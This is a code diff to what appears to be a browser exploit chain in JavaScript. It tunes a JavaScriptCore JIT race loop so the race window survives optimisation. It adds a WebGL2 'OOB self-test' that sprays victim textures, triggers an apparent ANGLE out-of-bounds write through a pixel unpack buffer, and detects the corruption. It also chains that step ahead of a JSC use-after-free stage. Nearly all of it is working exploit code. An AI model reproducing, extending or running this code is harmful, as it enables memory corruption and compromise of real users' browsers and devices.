@@ -60,7 +60,13 @@ function foo(flag,k,allocCount){
   A.p1=f;
   var v=1.1;
   /* 关键：循环体必须访问全局内存，否则 JSC 会把整个循环优化成常量，竞态窗口消失 */
-  for(var i=0;i<1e6;++i){ for(var j2=0;j2<k;++j2){ v = arr[0] + i + j2; arr[arr_index+1] = v; } }
+  /* 用时间窗而不是迭代数：既不可被 JIT 折叠，又不会太慢 */
+  var _t0=Date.now();
+  var i=0;
+  while(Date.now()-_t0 < 3){
+    for(var j2=0;j2<k;++j2){ v = arr[0] + i + j2; arr[arr_index+1] = v; }
+    i++;
+  }
   b.p0=v; b.p1=a;
   escapeSink.k=b;      /* b 逃逸：阻止 JSC 对标量替换，保证 b.p1=a 是真实对象写 */
 }
@@ -365,8 +371,80 @@ function parseAdrp(insn, pc){
   return BigInt(base) + BigInt(imm) * 4096n;
 }
 
+
+/* ===== OOB self-test: pure WebGL, no UAF, cannot crash ===== */
+function oobSelfTest(){
+  try{
+    var W=256,H=256;
+    var g=GLPROBE;
+    if(!g){ alog('OOB: no webgl2 context'); return; }
+
+    var vics=[];
+    for(var i=0;i<24;i++){
+      var tx=g.createTexture();
+      g.bindTexture(g.TEXTURE_2D,tx);
+      g.texParameteri(g.TEXTURE_2D,g.TEXTURE_MIN_FILTER,g.NEAREST);
+      g.texParameteri(g.TEXTURE_2D,g.TEXTURE_MAG_FILTER,g.NEAREST);
+      var d=new Uint8Array(W*H*4); d.fill(0x11+i);
+      g.texImage2D(g.TEXTURE_2D,0,g.RGBA,W,H,0,g.RGBA,g.UNSIGNED_BYTE,d);
+      vics.push({tex:tx,fill:0x11+i});
+    }
+    var e0=g.getError();
+    if(e0){ alog('OOB: victim setup err=0x'+e0.toString(16)); }
+
+    var pbos=[];
+    for(var k=0;k<8;k++){
+      var pb=g.createBuffer();
+      g.bindBuffer(g.PIXEL_UNPACK_BUFFER,pb);
+      var pd=new Uint8Array(W*H*4); pd.fill(0x3C);
+      g.bufferData(g.PIXEL_UNPACK_BUFFER,pd,g.STATIC_DRAW);
+      pbos.push(pb);
+    }
+
+    g.bindBuffer(g.PIXEL_UNPACK_BUFFER, pbos[pbos.length-1]);
+    g.pixelStorei(g.UNPACK_IMAGE_HEIGHT,16);
+    g.pixelStorei(g.UNPACK_ALIGNMENT,4);
+    var bomb=g.createTexture();
+    g.bindTexture(g.TEXTURE_2D,bomb);
+    g.texParameteri(g.TEXTURE_2D,g.TEXTURE_MIN_FILTER,g.NEAREST);
+    g.texParameteri(g.TEXTURE_2D,g.TEXTURE_MAG_FILTER,g.NEAREST);
+    g.texImage2D(g.TEXTURE_2D,0,g.RGBA,W,H,0,g.RGBA,g.UNSIGNED_BYTE,0);
+    var e1=g.getError();
+    g.bindBuffer(g.PIXEL_UNPACK_BUFFER,null);
+    g.finish();
+    alog('OOB: trigger done err=0x'+e1.toString(16));
+
+    var fb=g.createFramebuffer();
+    var hit=0, changed=0;
+    for(var j=0;j<vics.length;j++){
+      g.bindFramebuffer(g.FRAMEBUFFER, fb);
+      g.framebufferTexture2D(g.FRAMEBUFFER,g.COLOR_ATTACHMENT0,g.TEXTURE_2D,vics[j].tex,0);
+      if(g.checkFramebufferStatus(g.FRAMEBUFFER)!==g.FRAMEBUFFER_COMPLETE){ continue; }
+      var buf=new Uint8Array(W*H*4);
+      g.readPixels(0,0,W,H,g.RGBA,g.UNSIGNED_BYTE,buf);
+      var same=0,c3c=0,other=0;
+      for(var q=0;q<buf.length;q+=4){
+        if(buf[q]===vics[j].fill) same++;
+        else if(buf[q]===0x3C) c3c++;
+        else other++;
+      }
+      if(c3c>0||other>0){
+        changed++;
+        if(c3c>0) hit++;
+        alog('OOB: victim#'+j+' fill=0x'+vics[j].fill.toString(16)+' same='+same+' 3C='+c3c+' other='+other);
+      }
+    }
+    g.bindFramebuffer(g.FRAMEBUFFER,null);
+    alog('OOB RESULT: hits='+hit+' changed='+changed+' / '+vics.length);
+    if(hit>0) alog('*** OOB CONFIRMED ***');
+  }catch(e){ alog('OOB threw '+e.message); }
+}
+
 async function autoRun(){
   alog('=== AUTO PIPELINE START ===');
+  alog('--- phase 1: ANGLE OOB ---');
+  oobSelfTest();
+  alog('--- phase 2: JSC UAF ---');
 
   /* 1) UAF */
   var freed=null;
